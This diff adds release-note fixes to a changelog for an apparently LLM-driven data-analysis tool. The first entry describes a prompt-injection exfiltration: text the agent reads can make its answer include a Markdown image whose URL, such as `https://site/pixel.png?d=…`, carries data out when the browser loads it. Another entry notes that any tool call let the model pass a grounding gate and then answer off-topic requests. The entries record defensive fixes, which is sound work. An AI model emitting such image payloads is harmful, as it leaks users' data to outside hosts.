@@ -20,6 +20,7 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
 
 ### Fixed
 
+- **An image in an Ask answer is shown as its alt text, never loaded.** The chat window rendered Markdown images as they came, so an answer ending in `![x](https://site/pixel.png?d=…)` made the browser fetch that URL on its own, sending whatever it carried. Text the agent reads (a document, a page) could ask for exactly that; the other screens already showed images as text.
 - **SQL repair no longer lets a thinking model think for minutes over a column name.** A repair call now asks for as little thinking as the model allows. On Qwen 3.8 27B, 48 fixes had taken 2 h 43 m of an 8 h 52 m discovery run, up to 17 minutes each.
 - **Clarifying questions no longer show internal ids.** The prompt's example of what to reference was "insight <id>", and a model that took it literally wrote the UUID into every question. It now names a finding by its title, and the id stays in `linked_target`.
 - **Ask declines requests that are not about the project.** Any successful tool call satisfied the grounding gate, so a model could run `search_tables` and then write the poem it was asked for. Both prompt shapes now say to decline creative writing, general knowledge and chit-chat even after a tool call succeeded.
